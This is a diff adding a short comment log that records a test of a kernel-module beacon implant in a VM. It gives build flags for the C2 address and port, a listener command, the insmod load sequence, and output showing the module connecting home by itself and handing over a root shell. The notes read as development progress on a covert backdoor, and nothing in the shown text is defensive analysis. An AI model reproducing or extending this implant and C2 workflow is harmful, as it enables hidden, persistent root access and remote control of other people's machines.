@@ -1,0 +1,16 @@
+# Beacon call-home — VM 112, md5 7e96afc6 (BEACON_INTERVAL=30, jitter 0/10),
+# 2026-12-10 (round 40 re-verification on a clean rollback).
+#
+# Build: make BEACON_INTERVAL=30 BEACON_STARTUP_JITTER=10 BEACON_JITTER=0
+#        C2_IP=127.0.0.1 C2_PORT=9443  (repo defaults stay 3600 s / 8443)
+# Sequence: c2_session.py --listen 9443 --auto-cmd 'id' --timeout 60 starts
+# first, then insmod; NO ICMP trigger, NO inbound packet.
+#
+# Observed within 75 s of insmod:
+#   [+] connection from 127.0.0.1:38546
+#   [+] session established
+#   # id
+#   uid=0(root) gid=0(root) groups=0(root)
+#
+# The kthread started, slept its jittered startup window, connected on its
+# own, and returned a root shell: the callback path is proven end to end.
